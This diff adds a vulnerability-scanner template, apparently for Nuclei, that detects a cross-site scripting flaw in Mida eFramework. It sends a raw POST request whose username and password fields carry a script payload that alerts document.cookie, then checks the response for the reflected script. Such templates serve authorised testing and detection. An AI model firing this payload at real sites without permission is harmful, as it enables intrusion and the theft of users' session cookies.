@@ -1,0 +1,39 @@
+id: mida-eframework-xss
+name: Mida eFramework - Cross-Site Scripting
+author: pikpikcu
+severity: high
+description: Mida eFramework contains a cross-site scripting vulnerability. An attacker can execute arbitrary script in the browser of an unsuspecting user in the context of the affected site. This can allow the attacker to steal cookie-based authentication credentials and launch other attacks.
+tags:
+- mida
+- xss
+- edb
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/48768
+info:
+  cwe-id: CWE-80
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /MUP/ HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    Referer: {{Host}}/MUP
+
+
+    UPusername=%22%3E%3Cscript%3Ejavascript%3Aalert%28document.cookie%29%3C%2Fscript%3E&UPpassword=%22%3E%3Cscript%3Ejavascript%3Aalert%28document.cookie%29%3C%2Fscript%3E'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    words:
+    - '"><script>javascript:alert(document.cookie)</script>'
